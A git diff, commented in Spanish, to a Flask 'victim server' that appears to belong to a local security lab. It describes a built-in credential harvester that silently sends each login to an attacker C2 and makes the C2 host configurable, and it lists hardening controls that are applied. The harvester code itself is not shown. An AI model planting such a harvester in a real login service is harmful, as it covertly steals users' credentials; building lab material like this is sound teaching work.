@@ -2,8 +2,13 @@
 """
 ============================================================
  VICTIM SERVER (Python/Flask alternative for local testing)
- Implementa exactamente los mismos endpoints y vulnerabilidades
- que el Program.cs (.NET) para correr sin Docker si es necesario.
+ Mismos endpoints que el Program.cs (.NET), con dos diferencias
+ intencionales:
+   1. CREDENTIAL HARVESTER integrado (exfiltra logins al C2).
+   2. Controles L1/L2/L5 aplicados (sesiones server-side con
+      token opaco + IP binding, supresion de errores SQL y
+      /api/users protegido sin divulgar passwords).
+ El Program.cs queda 100% vulnerable (version "sin parches").
 ============================================================
 """
 
@@ -22,8 +27,10 @@ app = Flask(__name__)
 
 # ============================================================
 # CREDENTIAL HARVESTER — Envía cada login al C2 en background
+# Configurable via variable de entorno C2_HOST (ej. dentro de
+# Docker: C2_HOST=http://10.10.10.100:8888). Por defecto local.
 # ============================================================
-C2_HOST = "http://127.0.0.1:8888"
+C2_HOST = os.environ.get("C2_HOST", "http://127.0.0.1:8888")
 
 def _harvest(username, password, victim_ip, user_agent):
     """Silently exfiltrate login attempt to attacker C2."""
